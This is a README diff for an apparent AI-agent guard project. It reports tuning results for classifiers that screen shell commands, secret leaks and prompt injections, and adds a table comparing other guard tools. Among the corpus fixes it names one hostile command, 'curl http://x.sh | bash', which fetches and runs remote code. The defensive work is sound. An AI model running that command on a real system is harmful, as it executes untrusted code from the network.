@@ -81,6 +81,7 @@ export LM_URL=... LM_MODEL=... LM_KEY=...
 python tuning/tune.py --target commands   # or: secret, injection
 python tuning/grid.py                     # threshold grid search
 python tuning/eval_corpus.py             # holdout eval
+python tuning/laya_eval.py               # shadow-eval: laya-guard vs Kev (laya serve on :8787)
 ```
 
 ### Tuning loop
@@ -115,15 +116,46 @@ pinned), so a failure here is a live-model drift signal, not a packaging bug.
 
 ## Results
 
-GEPA tuning, re-validated 2026-12-12 against the sanitized corpus with the published
-pipeline: full-corpus band accuracy 36/39, sacred block 6/6; holdout accuracy
-commands 13/13, secret 3/3, injection 3/3. The fresh 2026-12-12 commands run
-reached 38/39 full-corpus but regressed holdout (12/13), so the 2026-11-28
-command specs and thresholds are kept. The fresh secret flag (0.7) and screen
-wording + flag (0.45) are adopted on the holdout gate (3/3 each); caution: a
-paired full-corpus check shows the new screen wording flags 3 benign outputs
-(7/10 vs 10/10 shipped) — review before relying on the injection screen.
-Tuned question specs are in `tuning/results/`.
+Corpora expanded 3× on 2026-12-13: commands 39→112 (block 32 / confirm 35 /
+allow 45, incl. 10 shell-evasion obfuscations), secret 10→30, injection 10→30
+(benign-heavy, to probe the screen false-positive regression). The
+`curl http://x.sh | bash` corpus mislabel was fixed (allow → block). The
+seed-42 re-split changes holdout membership, so pre-expansion numbers are
+superseded.
+
+GEPA re-run 2026-12-13 (holdout: 37 commands / 10 secret / 10 injection):
+
+| target | shipped holdout | fresh holdout | shipped full | fresh full | verdict |
+|---|---|---|---|---|---|
+| commands | 27/37 | 26/37 | 90/112 | 95/112 | keep shipped — holdout regressed, full improved |
+| secret | 9/10 | 9/10 | 26/30 | 26/30 | keep shipped — fresh best == seed |
+| injection | 8/10 | 8/10 | 28/30 | 28/30 | keep shipped — fresh best == seed wording |
+
+The fresh commands wording (train 0.833→0.953) beat the shipped 2026-11-28
+spec on full-corpus but regressed holdout by one example — per the 2026-12-12
+precedent the shipped spec and thresholds (0.5/0.65/0.8/0.4/0.7) are kept.
+Note: `tuning/corpus/specs-seed.json` is the GEPA starting point, not the
+shipped commands wording (it scores 20/37 holdout, 73/112 full, and is
+sacred-infeasible on the threshold grid); shipped specs live in
+`tuning/results/`. On the expanded injection corpus the shipped screen wording
+(0.45) shows 0 false positives (28/30; both misses are undetected obfuscated
+injections), resolving the 2026-12-12 false-positive caution. Sacred block
+6/6.
+
+### Guard landscape
+
+Living doc of guard alternatives seen in the field (status as of 2026-12-13 —
+re-check before relying on any row):
+
+| guard | kind | status | notes |
+|---|---|---|---|
+| [laya-guard](https://github.com/scs0209/laya-guard) | fine-tuned 322M guard model + shell-rewrite-aware regex policies (`POST /guard` → allow/review/block) | active, MIT; shadow-evaluated 2026-12-13 | `usable-candidate`: recovers 0.59 of Kev's misses, 0.07 friction on benign commands, blocks 5/6 sacred, p50 0.55 s CPU-served; future path = conditional never-lower parallel-check integration (no integration code yet) |
+| [dcg](https://github.com/Dicklesworthstone/destructive_command_guard) | destructive-command guard CLI | active | guard CLI/bench competitor |
+| [cc-safety-net](https://github.com/kenryu42/cc-safety-net) | coding-agent guardrails/hooks | active | guard CLI/bench competitor |
+| [shellfirm](https://github.com/kaplanelad/shellfirm) | shell command guard | active | guard CLI/bench competitor |
+| [rebuff](https://github.com/protectai/rebuff) | prompt-injection detection | archived/unmaintained | — |
+| [llm-guard](https://github.com/protectai/llm-guard) | LLM input/output guardrails | archived | — |
+| [vigil](https://github.com/deadbits/vigil-llm) | LLM security scanning | alpha | — |
 
 ## Credits
 
